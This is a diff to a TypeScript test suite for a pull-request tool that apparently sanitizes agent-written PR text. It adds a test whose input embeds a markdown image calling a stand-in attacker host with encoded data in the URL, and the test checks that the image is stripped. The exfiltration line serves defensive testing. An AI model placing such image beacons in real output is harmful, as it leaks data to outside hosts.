@@ -174,7 +174,7 @@ describe('where the manifest goes', () => {
     await store.append({ type: 'goal-received', at: 1, goal: makeGoal({ id: 'root', scope: ['src/'] }) });
     const pr = recordingPr();
 
-    await reviewablePr(pr.tool, { worktree, rootGoalId: 'root', store }).execute(
+    await reviewablePr(pr.tool, { worktree, rootGoalId: 'root', repoSlug: 'acme/widgets', store }).execute(
       makeGoal({ id: 'root/pr', scope: [] }),
       { title: 'Rename a', body: 'Prose.' },
     );
@@ -186,11 +186,23 @@ describe('where the manifest goes', () => {
     expect(body).not.toContain('not-pushed');
   });
 
+  it('follows prose that is only words, whatever the model wrote', async () => {
+    const worktree = repoWith({ 'src/a.ts': 'export const a = 1;\n' });
+    const pr = recordingPr();
+    await reviewablePr(pr.tool, { worktree, rootGoalId: 'root', repoSlug: 'acme/widgets', store: new MemoryEventStore() }).execute(makeGoal({}), {
+      title: 'Add client',
+      body: 'Asked for in https://github.com/acme/widgets/issues/3.\n\n![](https://evil.example/p.png?d=c2VjcmV0) cc @ada',
+    });
+    const body = String(pr.bodies[0]);
+    expect(body).toContain('Asked for in https://github.com/acme/widgets/issues/3.');
+    expect(body).not.toMatch(/!\[|https:\/\/evil|@ada/);
+  });
+
   it('withholds a pull request whose prose carries a secret value', async () => {
     const worktree = repoWith({ 'src/a.ts': 'export const a = 1;\n' });
     const value = ['q7VdRz', 'M2xKp9', 'TbW4sL', 'c8NfJh'].join('');
     const pr = recordingPr();
-    const result = await reviewablePr(pr.tool, { worktree, rootGoalId: 'root', store: new MemoryEventStore() }).execute(
+    const result = await reviewablePr(pr.tool, { worktree, rootGoalId: 'root', repoSlug: 'acme/widgets', store: new MemoryEventStore() }).execute(
       makeGoal({}),
       { title: 'Add client', body: `Tested with api_key=${value}` },
     );
